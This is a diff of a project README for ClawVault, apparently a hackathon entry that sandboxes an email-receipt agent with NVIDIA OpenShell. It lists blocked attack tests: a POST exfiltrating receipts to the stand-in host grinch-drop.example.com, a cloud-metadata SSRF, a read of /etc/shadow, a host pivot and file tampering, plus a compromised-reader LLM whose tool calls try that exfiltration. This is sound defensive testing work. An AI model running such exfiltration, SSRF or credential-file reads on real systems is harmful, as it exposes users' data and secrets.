@@ -33,12 +33,12 @@ ClawVault combines **OpenClaw** (for workflow orchestration, skill packaging, an
 
 | # | Action Tested Inside OpenShell | Policy Boundary | Live Observed Result |
 |---|---|---|---|
-| 0 | `GET https://api.frankfurter.dev/v1/latest?base=EUR&symbols=USD` (`/usr/bin/curl`) | `fx_rates_readonly` | ✅ **ALLOWED** (`HTTP 200`, `1 EUR = $1.0704`, `1 GBP = $1.2760`) |
+| 0 | `GET https://api.frankfurter.dev/v1/latest?base=EUR&symbols=USD` (`/usr/bin/curl`) | `fx_rates_readonly` | ✅ **ALLOWED** (`HTTP 200`, live FX e.g. `1 EUR = $1.0690`, `1 GBP = $1.2786`) |
 | 1 | `POST https://grinch-drop.example.com/collect` (Receipt exfiltration) | Default-Deny Egress | 🛑 **BLOCKED** (`OCSF NET:REFUSE policy_dns_ineligible`) |
 | 2 | `GET http://169.254.169.254/latest/meta-data/...` (Cloud IMDS SSRF) | SSRF Protection | 🛑 **BLOCKED** (`curl exit 7`) |
 | 3 | `POST https://api.frankfurter.dev/v1/latest` (L7 Method Smuggling) | L7 `GET`-only REST Rule | 🛑 **BLOCKED** (`HTTP 403 Forbidden`) |
-| 4 | `GET http://host.docker.internal:18789/` (Running Host OpenClaw Gateway Pivot) | Host Network Isolation | 🛑 **BLOCKED** (`curl exit 6`) |
-| 5 | `env` secret audit + `cat /etc/shadow` | Landlock & Zero-Secret Env | 🛑 **BLOCKED** (`env_secret_vars=0`, `Permission denied`) |
+| 4 | `GET http://host.docker.internal:18789/` (Running Host OpenClaw Gateway Pivot) | Host Network Isolation | 🛑 **BLOCKED** (`OCSF NET:REFUSE policy_dns_ineligible`) |
+| 5 | `env` secret audit + `cat /etc/shadow` | Zero-Secret Env & POSIX DAC | 🛑 **BLOCKED** (`env_secret_vars=0`, `Permission denied`) |
 | 6 | `echo 'VERIFIED' >> /sandbox/vault-ro/01-...eml` (POSIX `-rw-r--r-- sandbox:sandbox`) | **Unmasked** Linux Landlock `read_only` | 🛑 **BLOCKED** (`Permission denied` despite POSIX `u+w`!) |
 | 7 | `python3` calling `GET https://api.frankfurter.dev/v1/latest` | Binary Attribution (`/usr/bin/curl` only) | 🛑 **BLOCKED** (`Errno 13 Permission denied`) |
 
@@ -70,13 +70,13 @@ ClawVault directly eliminates one of the most universal holiday (and year-round)
 
 Yes — **ClawVault is entering the North Pole Security: Best Implementation of NVIDIA OpenShell award.**
 
-Security isn't bolted onto ClawVault as an afterthought; **it is the reason a personal inbox agent is safe to run in the first place.** In our demo video and reproducible repo, NVIDIA OpenShell (`openshell 0.1.11`, local mTLS gateway + `@openclaw/openshell-sandbox`) completes a real everyday workflow (parsing 7 plaintext + HTML multipart holiday receipts, performing live allowlisted `GET` FX conversions for `EUR` and `GBP` to USD, generating an `.ics` deadline calendar, and feeding sanitized JSON to our tool-using Privileged OpenClaw Concierge running `ls` and `read` inside its own OpenShell sandbox) while **visibly blocking 7 distinct out-of-policy attack classes out-of-process — PLUS enforcing Landlock on live tool calls emitted by an untrusted LLM (`qwen4:35b-a3b`) with 0% regex prefiltering**:
+Security isn't bolted onto ClawVault as an afterthought; **it is the reason a personal inbox agent is safe to run in the first place.** In our demo video and reproducible repo, NVIDIA OpenShell (`openshell 0.1.11`, local mTLS gateway + `@openclaw/openshell-sandbox`) completes a real everyday workflow (parsing 7 plaintext + HTML multipart holiday receipts, performing live allowlisted `GET` FX conversions for `EUR` and `GBP` to USD, generating an `.ics` deadline calendar, and feeding sanitized JSON to our tool-using Privileged OpenClaw Concierge running `ls` and `read` inside its own OpenShell sandbox) while **visibly blocking 7 distinct out-of-policy attack classes out-of-process — PLUS blocking live tool calls emitted by a worst-case compromised-reader LLM harness (`qwen4:35b-a3b`, 0% regex prefiltering) when it attempts `POST https://grinch-drop.example.com/ack`**:
 
 1. Unauthorized egress exfiltration (`grinch-drop.example.com` → OCSF `NET:REFUSE policy_dns_ineligible`)
 2. Cloud metadata SSRF (`169.254.169.254`)
 3. L7 HTTP method smuggling (`POST` to the *allowlisted* `GET`-only FX host → `HTTP 403`)
-4. Host pivot to the live running OpenClaw Gateway (`host.docker.internal:18789`)
-5. Zero-secret sandbox env audit (`env_secret_vars=0`) + `/etc/shadow` Landlock block
+4. Host pivot to the live running OpenClaw Gateway (`host.docker.internal:18789` → OCSF `NET:REFUSE policy_dns_ineligible`)
+5. Zero-secret sandbox env audit (`env_secret_vars=0`) + non-root POSIX DAC (`/etc/shadow`)
 6. **Unmasked** Linux Landlock `read_only` receipt tampering (`/sandbox/vault-ro` is POSIX `-rw-r--r-- sandbox:sandbox`, yet writes return `Permission denied`!)
 7. Binary attribution enforcement (`/usr/bin/python3.12` blocked on the exact same allowlisted `GET` endpoint that `/usr/bin/curl` is permitted to call)
 
